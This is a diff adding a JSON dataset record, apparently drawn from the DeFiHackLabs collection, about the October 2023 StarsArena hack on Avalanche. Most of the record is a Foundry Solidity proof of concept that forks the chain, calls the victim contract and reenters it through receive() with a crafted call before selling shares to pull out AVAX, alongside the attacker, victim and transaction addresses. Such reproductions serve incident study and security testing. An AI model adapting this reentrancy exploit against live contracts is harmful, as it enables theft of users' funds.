@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20231001_starsarena",
+  "slug": "starsarena_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "StarsArena",
+  "attack_date": "2023-10-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "StarsArena - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~3M$\n// Attacker : https://snowtrace.io/address/0xa2ebf3fcd757e9be1e58b643b6b5077d11b4ad7a\n// Attack Contract : https://snowtrace.io/address/0x7f283edc5ec7163de234e6a97fdfb16ff2d2c7ac\n// Victim Contract : https://snowtrace.io/address/0xa481b139a1a654ca19d2074f174f17d7534e8cec\n// Attack Tx : https://snowtrace.io/tx/0x4f37ffecdad598f53b8d5a2d9df98e3c00fbda4328585eb9947a412b5fe17ac5\n\n// @Analysis\n// https://twitter.com/BlockSecTeam/status/1710556926986342911\n// https://twitter.com/Phalcon_xyz/status/1710554341466395065\n// https://twitter.com/peckshield/status/1710555944269292009\n\ncontract ContractTest is Test {\n    address private constant victimContract = 0xA481B139a1A654cA19d2074F174f17D7534e8CeC;\n    bool private reenter = true;\n\n    function setUp() public {\n        vm.createSelectFork(\"avalanche\", 36_136_405);\n    }\n\n    function testExploit() public {\n        deal(address(this), 1 ether);\n\n        emit log_named_decimal_uint(\"Attacker AVAX balance before exploit\", address(this).balance, 18);\n\n        (bool success,) = victimContract.call{value: 1 ether}(\n            abi.encodeWithSelector(bytes4(0xe9ccf3a3), address(this), true, address(this))\n        );\n        require(success, \"Call to function with selector 0xe9ccf3a3 fail\");\n\n        (bool success2,) = victimContract.call(abi.encodeWithSignature(\"sellShares(address,uint256)\", address(this), 1));\n        require(success2, \"Call to sellShares() fail\");\n\n        emit log_named_decimal_uint(\"Attacker AVAX balance after exploit\", address(this).balance, 18);\n    }\n\n    receive() external payable {\n        if (reenter == true) {\n            (bool success,) = victimContract.call(abi.encodeWithSelector(bytes4(0x5632b2e4), 91e9, 91e9, 91e9, 91e9));\n            require(success, \"Call to function with selector 0x5632b2e4 fail\");\n            reenter = false;\n        }\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-10/StarsArena_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/BlockSecTeam/status/1710556926986342911",
+      "https://twitter.com/Phalcon_xyz/status/1710554341466395065",
+      "https://twitter.com/peckshield/status/1710555944269292009"
+    ]
+  }
+}
